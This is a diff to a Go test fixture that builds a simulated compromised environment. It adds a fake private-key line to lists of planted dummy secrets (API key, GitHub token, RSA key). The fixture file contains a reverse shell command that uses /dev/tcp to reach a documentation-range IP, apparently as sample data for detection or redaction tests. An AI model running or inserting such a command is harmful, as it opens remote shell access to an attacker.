@@ -68,7 +68,7 @@ func buildCompromisedFixture(t *testing.T) (string, []string, string) {
 		"UltraSecretPostgresPwd88",
 		"sk-ant-api03-SuperSecretAnthropicKey1234567890",
 		"ghp_1234567890abcdefghijklmnopqrstuvwxyz",
-		"MIIEpAIBAAKCAQEAfakePrivateKeyBodyLine12345",
+		"MIIEpAIBAAKCAQEAfakePrivateKeyBodyLine12345", "fakeLastLine",
 	}
 
 	writeFixtureFile(t, root, "meta/started_at", "2026-12-09T11:55:00Z\n", 0o644)
@@ -177,6 +177,7 @@ func buildCompromisedFixture(t *testing.T) (string, []string, string) {
 		"export GITHUB_TOKEN=ghp_1234567890abcdefghijklmnopqrstuvwxyz",
 		"-----BEGIN RSA PRIVATE KEY-----",
 		"MIIEpAIBAAKCAQEAfakePrivateKeyBodyLine12345",
+		"fakeLastLine/tmp/67890==",
 		"-----END RSA PRIVATE KEY-----",
 		"bash -i >& /dev/tcp/198.51.100.77/4444 0>&1",
 	}, "\n")+"\n", 0o600)
